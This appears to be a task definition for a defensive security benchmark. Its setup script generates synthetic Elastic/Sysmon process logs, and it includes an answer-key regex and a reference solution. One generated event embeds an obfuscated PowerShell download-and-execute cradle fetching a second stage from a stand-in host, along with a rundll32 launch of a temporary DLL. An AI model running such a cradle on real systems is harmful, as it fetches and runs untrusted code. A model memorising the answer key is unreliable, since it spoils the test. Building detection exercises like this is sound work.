@@ -1,0 +1,67 @@
+harness = "bsoc"
+prompt = "process-events.ndjson is an export of process creation events from Elastic (one search hit per line, ECS fields). One workstation downloaded a second-stage payload with an obfuscated PowerShell command. Which host was it, which user ran it, and what is the full URL of the payload? Reply with host, user and URL."
+timeout_s = 900
+tags = ["defence", "elastic", "ecs", "powershell"]
+git = false
+
+[setup]
+script = '''
+python3 - <<'PY'
+import base64, datetime, json, random
+rng = random.Random(1337)
+def enc(cmd):
+    return base64.b64encode(cmd.encode("utf-16-le")).decode()
+t = datetime.datetime(2026, 3, 2, 7, 0, 0)
+hits = []
+def ev(host, user, parent, name, cmdline):
+    global t
+    t += datetime.timedelta(seconds=rng.randint(5, 300))
+    src = {"@timestamp": t.strftime("%Y-%m-%dT%H:%M:%S.000Z"),
+           "event": {"category": ["process"], "type": ["start"], "code": "1", "dataset": "windows.sysmon_operational"},
+           "host": {"name": host, "os": {"type": "windows"}}, "user": {"name": user, "domain": "CORP"},
+           "process": {"name": name, "executable": f"C:\\Windows\\System32\\{name}", "command_line": cmdline,
+                       "parent": {"name": parent}}}
+    hits.append({"_index": ".ds-logs-windows.sysmon_operational-default-2026.03.02-000001",
+                 "_id": f"{rng.getrandbits(64):016x}", "_source": src})
+hosts = [f"WS-{d}-{n:02d}" for d in ("FIN", "HR", "ENG") for n in range(1, 9)]
+users = ["j.doe", "a.meyer", "p.huber", "s.keller", "r.baumann", "l.frei", "m.weber"]
+benign = [("explorer.exe", "chrome.exe", "\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\""),
+          ("explorer.exe", "OUTLOOK.EXE", "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE\""),
+          ("services.exe", "svchost.exe", "C:\\Windows\\system32\\svchost.exe -k netsvcs -p"),
+          ("explorer.exe", "powershell.exe", "powershell.exe -NoProfile -Command Get-ChildItem C:\\Users"),
+          ("cmd.exe", "powershell.exe", "powershell.exe -ExecutionPolicy Bypass -File C:\\IT\\inventory.ps1")]
+for _ in range(400):
+    p, n, c = rng.choice(benign)
+    ev(rng.choice(hosts), rng.choice(users), p, n, c)
+ev("SRV-ADM-01", "svc_maint", "svchost.exe", "powershell.exe",
+   "powershell.exe -NoProfile -EncodedCommand " + enc("Get-Service | Where-Object {$_.Status -eq 'Stopped'} | Out-File C:\\IT\\stopped.txt"))
+ev("WS-FIN-07", "j.doe", "WINWORD.EXE", "powershell.exe",
+   "powershell.exe -nop -w hidden -enc " + enc("IEX (New-Object Net.WebClient).DownloadString('http://cdn-update.example.net/a/stage2.ps1')"))
+ev("WS-FIN-07", "j.doe", "powershell.exe", "rundll32.exe", "rundll32.exe C:\\Users\\j.doe\\AppData\\Local\\Temp\\upd.dll,Start")
+for _ in range(100):
+    p, n, c = rng.choice(benign)
+    ev(rng.choice(hosts), rng.choice(users), p, n, c)
+rng.shuffle(hits)
+with open("process-events.ndjson", "w") as fh:
+    for h in hits:
+        fh.write(json.dumps(h) + "\n")
+PY
+'''
+
+[check]
+regex = '(?is)(?=.*\bWS-FIN-07\b)(?=.*\bj\.doe\b)(?=.*http://cdn-update\.example\.net/a/stage2\.ps1)'
+
+[solution]
+script = '''
+python3 - <<'PY'
+import base64, json, re
+for line in open("process-events.ndjson"):
+    s = json.loads(line)["_source"]
+    m = re.search(r"-enc(?:odedcommand)?\s+(\S+)", s["process"]["command_line"], re.I)
+    if m:
+        cmd = base64.b64decode(m.group(1)).decode("utf-16-le")
+        url = re.search(r"https?://[^'\"\s)]+", cmd)
+        if url:
+            print(s["host"]["name"], s["user"]["name"], url.group(0))
+PY
+'''
